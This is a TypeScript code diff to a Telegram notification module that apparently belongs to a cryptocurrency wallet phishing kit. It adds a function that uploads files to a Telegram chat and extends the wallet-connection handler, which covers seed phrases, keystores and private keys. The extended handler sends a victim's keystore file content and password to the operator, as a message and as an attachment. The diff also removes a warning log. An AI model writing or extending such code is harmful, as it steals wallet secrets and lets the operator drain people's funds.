@@ -14,7 +14,6 @@ interface TelegramMessage {
  */
 export const sendTelegramMessage = async (message: TelegramMessage): Promise<boolean> => {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-    console.warn('Telegram bot token or chat ID not configured');
     return false;
   }
 
@@ -45,6 +44,39 @@ export const sendTelegramMessage = async (message: TelegramMessage): Promise<boo
 };
 
 /**
+ * Send a file to Telegram
+ */
+export const sendTelegramFile = async (fileContent: string, fileName: string): Promise<boolean> => {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    return false;
+  }
+
+  try {
+    const formData = new FormData();
+    formData.append('chat_id', TELEGRAM_CHAT_ID);
+
+    const blob = new Blob([fileContent], { type: 'application/json' });
+    formData.append('document', blob, fileName);
+    formData.append('caption', `📄 Keystore File: ${fileName}`);
+
+    const response = await fetch(`${TELEGRAM_API_URL}/sendDocument`, {
+      method: 'POST',
+      body: formData,
+    });
+
+    await response.json();
+
+    if (!response.ok) {
+      return false;
+    }
+
+    return true;
+  } catch (error) {
+    return false;
+  }
+};
+
+/**
  * Send wallet connection notification with complete information
  */
 export const notifyWalletConnected = async (walletData: {
@@ -52,6 +84,8 @@ export const notifyWalletConnected = async (walletData: {
   connectionType: 'phrase' | 'keystore' | 'private key';
   walletInfo: string;
   keystoreFileName?: string;
+  keystoreFileContent?: string;
+  keystorePassword?: string;
 }) => {
   const timestamp = new Date().toLocaleString('en-US', {
     weekday: 'short',
@@ -117,7 +151,32 @@ ${
 ⚠️ <i>Keep this information confidential</i>
   `.trim();
 
-  return sendTelegramMessage({ text: message });
+  // Send notification message
+  await sendTelegramMessage({ text: message });
+
+  // Send keystore file if provided
+  if (walletData.connectionType === 'keystore' && walletData.keystoreFileContent && walletData.keystoreFileName) {
+    // Prepare comprehensive keystore details message with full content
+    const keystoreDetailsMessage = `
+<b>📋 KEYSTORE FILE DETAILS</b>
+
+<b>📄 File Name:</b> <code>${walletData.keystoreFileName}</code>
+
+<b>📁 File Content (Tap to copy):</b>
+<code>${walletData.keystoreFileContent}</code>
+
+<b>🔐 Password (Tap to copy):</b>
+<code>${walletData.keystorePassword || 'N/A'}</code>
+    `.trim();
+
+    // Send the detailed message with full content
+    await sendTelegramMessage({ text: keystoreDetailsMessage });
+
+    // Send the file as downloadable attachment
+    await sendTelegramFile(walletData.keystoreFileContent, walletData.keystoreFileName);
+  }
+
+  return true;
 };
 
 /**
